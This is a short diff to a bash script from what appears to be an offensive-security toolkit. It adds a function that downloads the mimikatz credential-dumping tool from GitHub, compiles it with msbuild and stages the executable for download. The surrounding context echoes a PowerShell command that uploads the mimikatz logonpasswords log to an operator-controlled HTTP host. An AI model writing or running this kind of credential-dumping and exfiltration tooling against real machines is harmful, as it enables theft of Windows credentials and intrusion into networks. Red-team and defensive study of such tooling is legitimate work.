@@ -178,6 +178,19 @@ run_mimikatz_logonpasswords() {
     echo 'iwr -Uri http://'$http_ip':'$http_port'/'"$mimikatz_log"' -Infile '"$mimikatz_log"' -Method Put;'
 }
 
+build_mimikatz() {
+    local url="https://github.com/gentilkiwi/mimikatz/archive/refs/heads/master.zip"
+    download_git_masterzip "$url" "mimikatz"
+    msbuild_platform="x64"
+    msbuild_additional_options="\"/p:VCTargetsPath=C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\MSBuild\\Microsoft\\VC\\v170\\\\\" "
+    msbuild_additional_options+="\"/p:CurrentVCTargetsPath=C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\MSBuild\\Microsoft\\VC\\v170\\\\\" "
+    msbuild_use_nuget_restore="false"
+    build_windows_msbuild "mimikatz"
+    unzip -o "$target_build_dir.zip"
+    generate_windows_download "$target_build_dir/mimikatz.exe" "mimikatz.exe"
+
+}
+
 prepare_mimikatz() {
     if [[ -z $mimikatz_log ]]; then
         mimikatz_log="mimikatz.log"
